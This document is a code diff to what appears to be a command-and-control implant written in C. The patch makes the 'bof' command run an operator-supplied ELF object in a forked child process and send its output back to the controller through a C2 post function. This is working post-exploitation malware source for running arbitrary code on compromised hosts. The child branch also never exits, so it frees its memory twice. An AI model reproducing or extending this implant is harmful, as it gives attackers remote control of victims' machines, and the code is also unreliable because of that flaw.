@@ -481,21 +481,116 @@ fail:
 /* Command entry point (called from main.c dispatch)                   */
 /* ------------------------------------------------------------------ */
 
+typedef struct {
+    uint8_t* elf;
+    size_t   elf_len;
+    char*    args;
+    int      args_len;
+} BofForkArgs;
+
+static const char* bof_format_output(int run_ok)
+{
+    if ( run_ok != 0 )
+        return "[bof] failed to load ELF object (invalid format or missing 'go' symbol)";
+    if ( g_bof_out && g_bof_out_len > 0 )
+        return g_bof_out;
+    return "[bof] executed (no output)";
+}
+
 void cmd_bof(uint32_t req_id, const uint8_t* elf_data, size_t elf_len,
-             char* args, int args_len) {
-    bof_out_reset();
+             char* args, int args_len)
+{
+    if ( async_job_active() ) {
+        async_job_reply_busy(req_id);
+        return;
+    }
+    if ( !elf_data || elf_len == 0 ) {
+        Buf* pkt = build_output_packet(req_id, COMMAND_ERROR, "[bof] no ELF data");
+        g_c2_post(pkt->data, pkt->size, NULL, NULL);
+        buf_free(pkt);
+        return;
+    }
 
-    int r = bof_run(elf_data, elf_len, args, args_len);
+    BofForkArgs* job = malloc(sizeof(*job));
+    if ( !job ) {
+        Buf* pkt = build_output_packet(req_id, COMMAND_ERROR, "[bof] out of memory");
+        g_c2_post(pkt->data, pkt->size, NULL, NULL);
+        buf_free(pkt);
+        return;
+    }
 
-    const char* out;
-    if (r != 0)
-        out = "[bof] failed to load ELF object (invalid format or missing 'go' symbol)";
-    else if (g_bof_out && g_bof_out_len > 0)
-        out = g_bof_out;
-    else
-        out = "[bof] executed (no output)";
+    job->elf = malloc(elf_len);
+    if ( !job->elf ) {
+        free(job);
+        Buf* pkt = build_output_packet(req_id, COMMAND_ERROR, "[bof] out of memory");
+        g_c2_post(pkt->data, pkt->size, NULL, NULL);
+        buf_free(pkt);
+        return;
+    }
+    memcpy(job->elf, elf_data, elf_len);
+    job->elf_len = elf_len;
 
-    Buf* pkt = build_output_packet(req_id, COMMAND_OUTPUT, out);
-    g_c2_post(pkt->data, pkt->size, NULL, NULL);
-    buf_free(pkt);
+    if ( args && args_len > 0 ) {
+        job->args = malloc((size_t)args_len + 1);
+        if ( !job->args ) {
+            free(job->elf);
+            free(job);
+            Buf* pkt = build_output_packet(req_id, COMMAND_ERROR, "[bof] out of memory");
+            g_c2_post(pkt->data, pkt->size, NULL, NULL);
+            buf_free(pkt);
+            return;
+        }
+        memcpy(job->args, args, (size_t)args_len);
+        job->args[args_len] = '\0';
+        job->args_len = args_len;
+    } else {
+        job->args = strdup("");
+        job->args_len = 0;
+    }
+
+    int pipefd[2];
+    if ( pipe(pipefd) != 0 ) {
+        free(job->args);
+        free(job->elf);
+        free(job);
+        Buf* pkt = build_output_packet(req_id, COMMAND_ERROR, "[bof] pipe() failed");
+        g_c2_post(pkt->data, pkt->size, NULL, NULL);
+        buf_free(pkt);
+        return;
+    }
+
+    pid_t pid = fork();
+    if ( pid < 0 ) {
+        close(pipefd[0]);
+        close(pipefd[1]);
+        free(job->args);
+        free(job->elf);
+        free(job);
+        Buf* pkt = build_output_packet(req_id, COMMAND_ERROR, "[bof] fork() failed");
+        g_c2_post(pkt->data, pkt->size, NULL, NULL);
+        buf_free(pkt);
+        return;
+    }
+
+    if ( pid == 0 ) {
+        close(pipefd[0]);
+        bof_out_reset();
+        int r = bof_run(job->elf, job->elf_len, job->args, job->args_len);
+        const char* out = bof_format_output(r);
+        char* copy = strdup(out ? out : "");
+        free(job->args);
+        free(job->elf);
+        free(job);
+        if ( !copy )
+            copy = strdup("[bof] out of memory");
+        async_job_child_send(pipefd[1], r != 0 ? 1 : 0, copy);
+        free(copy);
+    }
+
+    close(pipefd[1]);
+    free(job->args);
+    free(job->elf);
+    free(job);
+
+    async_job_start_parent(req_id, pid, pipefd[0]);
 }
